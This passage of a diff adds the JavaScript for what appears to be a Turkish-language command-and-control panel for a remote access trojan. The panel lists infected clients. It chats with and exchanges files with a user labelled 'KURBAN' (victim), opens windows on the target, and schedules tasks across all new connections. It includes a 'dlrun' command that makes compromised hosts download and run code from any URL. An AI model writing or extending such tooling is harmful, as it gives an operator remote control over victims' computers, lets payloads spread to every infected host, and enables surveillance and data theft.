+        item.innerHTML = `<span class="name">${name}</span> <span class="size">(${b64len.toLocaleString()} bayt)</span>`;
+        item.onclick = () => { const a = document.createElement("a"); a.href = url; a.download = name; a.click(); URL.revokeObjectURL(url); };
+        $("#chat-files").prepend(item);
+        chatMsg(`<span class="ts">${ts}</span><b>DOSYA:</b> ${name} — listedeki dosyaya tıklayarak indirin`, "file");
+      }
+    }
+  } catch (e) { /* boolean */ }
+}
+async function chatSend() {
+  const v = $("#chat-in").value.trim();
+  if (!v || !TARGET) return;
+  const res = await sendCmd("chat", "send\t" + v);
+  $("#chat-in").value = "";
+  chatMsg(`<span class="ts">${new Date().toLocaleTimeString()}</span><b>SEN:</b> ${v.replace(/</g, "&lt;")}`, "victim");
+  if (res) {
+    const out = b64ToText(res);
+    const lines = out.split("\n").filter(Boolean);
+    for (const l of lines) {
+      const p = l.split("\t");
+      if (p[0] === "M" && p[1] && p[2]) {
+        const ts = new Date(Number(p[1]) * 1000).toLocaleTimeString();
+        const txt = b64ToText(p[2]).replace(/</g, "&lt;");
+        chatMsg(`<span class="ts">${ts}</span><b>KURBAN:</b> ${txt}`, "victim");
+      } else if (p[0] === "F" && p[1] && p[2] && p[3]) {
+        const ts = new Date(Number(p[1]) * 1000).toLocaleTimeString();
+        const name = p[2].replace(/</g, "&lt;");
+        const blob = new Blob([b64ToBytes(p[3])]);
+        const url = URL.createObjectURL(blob);
+        const item = document.createElement("div");
+        item.className = "file-item";
+        const b64len = Math.floor(p[3].length * 3 / 4);
+        item.innerHTML = `<span class="name">${name}</span> <span class="size">(${b64len.toLocaleString()} bayt)</span>`;
+        item.onclick = () => { const a = document.createElement("a"); a.href = url; a.download = name; a.click(); URL.revokeObjectURL(url); };
+        $("#chat-files").prepend(item);
+        chatMsg(`<span class="ts">${ts}</span><b>DOSYA:</b> ${name} — listedeki dosyaya tıklayarak indirin`, "file");
+      }
+    }
+  }
+}
+$("#chat-send").addEventListener("click", chatSend);
+$("#chat-in").addEventListener("keydown", e => { if (e.key === "Enter") chatSend(); });
+$("#chat-file").addEventListener("click", () => $("#chat-file-input").click());
+$("#chat-file-input").addEventListener("change", async e => {
+  const f = e.target.files[0];
+  if (!f || !TARGET) return;
+  const buf = new Uint8Array(await f.arrayBuffer());
+  const pathBytes = new TextEncoder().encode(f.name);
+  const raw = new Uint8Array(pathBytes.length + 1 + buf.length);
+  raw.set(pathBytes, 0); raw[pathBytes.length] = 10; raw.set(buf, pathBytes.length + 1);
+  try {
+    await sendCmd("chat", "", bytesToB64(raw));
+    toast("dosya gönderildi");
+  } catch (err) { toast("dosya: " + err.message, true); }
+  e.target.value = "";
+});
+$("#chat-open").addEventListener("click", async () => {
+  if (!TARGET) return toast("hedef seç", true);
+  try { await sendCmd("chat", "open"); toast("pencere açıldı"); }
+  catch (e) { toast(e.message, true); }
+});
+$("#chat-close").addEventListener("click", async () => {
+  try { await sendCmd("chat", "close"); toast("pencere kapatıldı"); }
+  catch (e) { toast(e.message, true); }
+});
+$("#chat-auto").addEventListener("change", e => {
+  clearInterval(chatTimer);
+  if (e.target.checked) chatTimer = setInterval(chatFetch, 2000);
+});
+function loadChat() {
+  const c = TARGET && STATE && STATE.clients.find(x => x.id === TARGET);
+  $("#chat-hint").textContent = c ? c.host : "hedef seçin";
+  if ($("#chat-auto").checked) chatTimer = setInterval(chatFetch, 2000); else clearInterval(chatTimer);
+}
+
+let tkTimer = null;
+function tkFillTargets() {
+  const sel = $("#tk-target");
+  const cur = sel.value;
+  sel.innerHTML = `<option value="">Tüm bağlantılar (yeni her istemciye)</option>`;
+  (STATE.clients || []).forEach(c => {
+    sel.innerHTML += `<option value="${c.id}">${c.host} (${c.ip}) ${c.online ? "" : " — çevrimdışı"}</option>`;
+  });
+  if (cur && [...sel.options].some(o => o.value === cur)) sel.value = cur;
+}
+async function tkLoad() {
+  try {
+    const j = await jget("/api/tasks");
+    const tasks = j.tasks || [];
+    $("#tk-rows").innerHTML = tasks.map(t => {
+      const active = t.Enabled ? `<span style="color:var(--ok)">●</span>` : `<span style="color:var(--bad)">○</span>`;
+      const last = t.LastRun ? new Date(t.LastRun * 1000).toLocaleString() : "—";
+      const status = (t.LastStatus || "—").replace(/</g, "&lt;");
+      const cls = status.startsWith("hata") || status === "çevrimdışı" ? " style='color:var(--bad)'" : (status === "ok" ? " style='color:var(--ok)'" : "");
+      return `<tr>
+        <td class="mono muted">${t.ID}</td>
+        <td>${t.Target ? t.Target : "<span style='color:var(--dim)'>Tüm bağlantılar</span>"}</td>
+        <td>${t.Cmd}</td>
+        <td class="mono muted">${t.Cmd === "dlrun" ? "<span style='color:#c1121f'>[URL]</span> " + (t.Args||"") : (t.Args||"")}</td>
+        <td class="mono">${t.IntervalSec} sn</td>
+        <td>${active}</td>
+        <td class="mono">${last}</td>
+        <td${cls}>${status}</td>
+        <td class="mono">${t.Runs}</td>
+        <td><div class="rowacts">
+          <button data-run="${t.ID}">Çalıştır</button>
+          <button data-del="${t.ID}" class="danger">Sil</button>
+        </div></td>
+      </tr>`;
+    }).join("") || `<tr><td colspan="10" class="muted">yok</td></tr>`;
+    $$("#tk-rows button[data-run]").forEach(b => b.addEventListener("click", async () => {
+      try { await jpost("/api/tasks/run", { id: b.dataset.run }); toast("çalıştırıldı"); tkLoad(); }
+      catch (e) { toast(e.message, true); }
+    }));
+    $$("#tk-rows button[data-del]").forEach(b => b.addEventListener("click", async () => {
+      if (!confirm("Görev silinsin mi?")) return;
+      try { await fetch("/api/tasks/" + b.dataset.del, { method: "DELETE" }); toast("silindi"); tkLoad(); }
+      catch (e) { toast(e.message, true); }
+    }));
+  } catch (e) { $("#tk-rows").innerHTML = `<tr><td colspan="10" class="muted">hata: ${e.message}</td></tr>`; }
+}
+$("#tk-add").addEventListener("click", async () => {
+  const target = $("#tk-target").value || "";
+  const cmd = $("#tk-cmd").value;
+  let args = $("#tk-args").value.trim();
+  if (cmd === "dlrun") {
+    args = $("#tk-url").value.trim();
+    if (!args) return toast("url girin", true);
+    if (args.indexOf("http://") !== 0 && args.indexOf("https://") !== 0) return toast("sadece http/https url", true);
+  }
+  try {
+    await jpost("/api/tasks", {
+      target: target, cmd: cmd, args: args,
+      interval_sec: parseInt($("#tk-interval").value, 10) || 30, enabled: $("#tk-enabled").checked
+    });
+    toast("görev kaydedildi — " + (target ? "seçili hedef" : "tüm yeni bağlantilar"));
+    tkLoad();
+  } catch (e) { toast(e.message, true); }
+});
+
+$("#tk-cmd").addEventListener("change", e => {
+  const showUrl = e.target.value === "dlrun";
+  $("#tk-args-fld").style.display = showUrl ? "none" : "";
+  $("#tk-url-fld").style.display = showUrl ? "" : "none";
+});
+function loadTasks() {
+  tkFillTargets();
+  tkLoad();
+  clearInterval(tkTimer);
+  tkTimer = setInterval(tkLoad, 5000);
+}
+
+$("#dl-go").addEventListener("click", async () => {
+  const url = $("#dl-url").value.trim();
+  if (!url) return toast("url girin", true);
+  try {
+    const out = b64ToText(await sendCmd("dlrun", url));
+    $("#dl-log").textContent = "çalıştırıldı: " + out;
+    toast("dlrun tamam: " + out);
+  } catch (e) {
+    $("#dl-log").textContent = "hata: " + e.message;
+    toast("dlrun: " + e.message, true);
+  }
+});
+</script>
+</body>
+</html>
